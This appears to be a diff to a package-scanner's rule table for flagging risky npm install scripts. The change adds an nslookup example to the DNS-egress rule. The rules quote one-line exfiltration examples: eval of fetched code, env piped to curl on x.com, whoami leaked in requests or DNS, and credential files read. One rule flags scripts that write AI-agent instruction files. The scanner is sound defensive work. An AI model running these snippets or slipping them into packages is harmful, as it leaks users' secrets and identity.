@@ -121,7 +121,7 @@ JSON shape: `{"packages_scanned", "packages_with_install_scripts", "files_skippe
 | `install-runs-download` | HIGH | an install script makes network calls and also runs a value as code (`fetch(u).then(r => r.text()).then(t => eval(t))`) |
 | `install-env-egress` | HIGH | an install script turns all environment variables into text (`JSON.stringify(process.env)`) and also makes network calls, or a command sends them (`env \| curl -d @- x.com`) |
 | `install-identity-egress` | HIGH | an install command puts your user name or machine name in a request (`curl x.com/$(whoami)`). MEDIUM when a script reads both and makes network calls, as usage statistics also do |
-| `install-dns-egress` | HIGH | a script looks up a DNS name it builds from data about your computer (`dns.lookup(user + '.x.com')`) |
+| `install-dns-egress` | HIGH | a script looks up a DNS name it builds from data about your computer (`dns.lookup(user + '.x.com')`, `nslookup $(whoami).x.com`) |
 | `install-writes-agent-instructions` | MEDIUM | same, for `CLAUDE.md`, `AGENTS.md`, `GEMINI.md`, `SKILL.md`, `.cursorrules`, ... (scaffolding tools do this on purpose; check it is the tool you wanted) |
 | `install-credential-egress` | HIGH | one install script both mentions a credential file (`.ssh`, `id_rsa`, `.aws/credentials`, `.git-credentials`, gh `hosts.yml`, agent login files, `.npmrc`, `.kube/config`, browser logins, crypto wallets) and makes network calls |
 | `install-disguised-code` | HIGH | an install script runs or `require`s a font, image or media file as code (`node fonts/x.woff2`) |
